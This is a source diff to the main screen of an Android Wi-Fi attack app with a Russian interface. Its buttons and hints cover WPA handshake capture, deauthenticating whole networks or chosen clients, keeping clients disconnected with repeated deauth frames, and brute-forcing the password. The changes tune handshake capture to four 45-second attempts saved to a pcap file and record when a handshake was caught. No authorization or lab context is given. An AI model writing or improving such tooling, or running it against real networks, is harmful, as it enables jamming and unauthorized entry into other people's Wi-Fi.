@@ -48,10 +48,11 @@ public class MainActivity extends Activity {
         controlsScroll.addView(controls);
 
         TextView hints = new TextView(this);
-        hints.setText("1 скан · 2 поймать рукопожатие · 3 отключить всю сеть · 4 подобрать пароль · 5 найти устройства\n"
+        hints.setText("1 скан · 2 поймать рукопожатие (4 попытки по 45 с) · 3 отключить всю сеть · 4 подобрать пароль · 5 найти устройства\n"
             + "6/7 отключить всех/выбранное ОДИН РАЗ — клиент выбьет, он переподключится сам\n"
             + "8/9 держать отключёнными — деауты повторяются, пока не нажмёшь 10 «Стоп»\n"
-            + "галочки — чтобы отключить/держать несколько устройств сразу");
+            + "галочки — для нескольких устройств; отключение клиентов НЕ стирает пойманное рукопожатие —\n"
+            + "файл остаётся, кнопка 4 работает по нему в любой момент");
         hints.setTextSize(11);
         hints.setTextColor(Color.DKGRAY);
         controls.addView(hints);
@@ -162,7 +163,7 @@ public class MainActivity extends Activity {
         cap.setOnClickListener(v -> {
             String[] n = selected();
             if (n == null) { log.setText("Сначала выбери сеть"); return; }
-            runAsync("capturehs " + n[0] + " " + n[2] + " 60 /data/local/tmp/capauto.pcap", 200, this::badgeHandshake);
+            runAsync("capturehs " + n[0] + " " + n[2] + " 45 /data/local/tmp/capauto.pcap 4", 400, this::badgeHandshake);
         });
         deauth.setOnClickListener(v -> {
             String[] n = selected();
@@ -231,7 +232,12 @@ public class MainActivity extends Activity {
         java.util.regex.Matcher m = java.util.regex.Pattern
             .compile("EAPOL=(\\d+)").matcher(out == null ? "" : out);
         int n = m.find() ? Integer.parseInt(m.group(1)) : 0;
-        if (n >= 2) setBadge("Рукопожатие поймано (EAPOL=" + n + ") — можно подбирать", 0xFF2E7D32);
+        if (n >= 2) {
+            String t = new java.text.SimpleDateFormat("HH:mm", java.util.Locale.getDefault())
+                .format(new java.util.Date());
+            prefs.edit().putString("hs_time", t).putInt("hs_eapol", n).apply();
+            setBadge("Рукопожатие поймано (EAPOL=" + n + ", " + t + ") — можно подбирать", 0xFF2E7D32);
+        }
         else if (out != null && out.contains("EAPOL=0")) setBadge("Рукопожатия нет — нужен клиент, который переподключится", 0xFFC62828);
         else setBadge("Рукопожатие не поймано", 0xFF616161);
     }
